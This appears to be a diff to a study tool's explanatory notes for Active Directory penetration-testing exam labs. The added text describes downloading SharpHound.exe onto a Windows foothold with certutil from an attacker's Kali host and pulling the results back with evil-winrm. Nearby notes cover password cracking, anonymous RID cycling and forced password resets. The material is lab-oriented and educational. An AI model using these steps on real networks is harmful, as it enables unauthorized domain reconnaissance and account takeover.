@@ -434,7 +434,11 @@ john --show prints the master password when it has one. You then open the databa
 lookupsid.py domain/ip -no-pass cycles RIDs over an anonymous IPC session and prints names when the host allows it. | head caps the output.
 Access denied on all three means you wait for the exam password. You do not launch a giant name brute.`,
 
-  "ad-bh": `bloodhound-python is the collector. -u -p -d are user, password, domain. -ns points DNS at the DC. -c All runs every collector. --zip produces the file you import once.
+  "ad-bh": `On a domain-joined Windows host, SharpHound.exe is the collector. It uses native Windows APIs, so local admin, RDP, and PSRemote groups, active sessions, GPOs, and ACLs come back more reliably and more thoroughly than a remote Python collection from Kali.
+certutil -urlcache -split -f downloads SharpHound.exe from the desk file host at http://<KALI>/SharpHound.exe. iwr is Invoke-WebRequest, the PowerShell download. Save it to C:\\Windows\\Temp, or any folder you can write.
+-c All,GPOLocalGroup runs every collector, then GPO local-group correlation. --zipfilename bh.zip names the zip you pull back. -d is the domain and --domaincontroller is the DC, for when SharpHound cannot see them from the foothold.
+Pull bh.zip to Kali with evil-winrm download, or copy it over SMB, then import once.
+bloodhound-python is the collector when you only have domain creds from Kali and no Windows shell yet. -u -p -d are user, password, domain. -ns points DNS at the DC. -c All runs every collector. --zip produces the file you import once.
 The lines under the comments are queries you click in the BloodHound UI, not shell commands. You want one to three edges you recognise. Collecting a second time does not create a path that was not there. A finding is a short path you can perform. A second BloodHound collect with no new edge is noise.`,
 
   "ad-acl": `net rpc password sets a user's password over RPC. The user, the new password, -U domain/you%pass as the account that has the right, and -S the DC. You run it only when BloodHound says ForceChangePassword or GenericAll on that user.
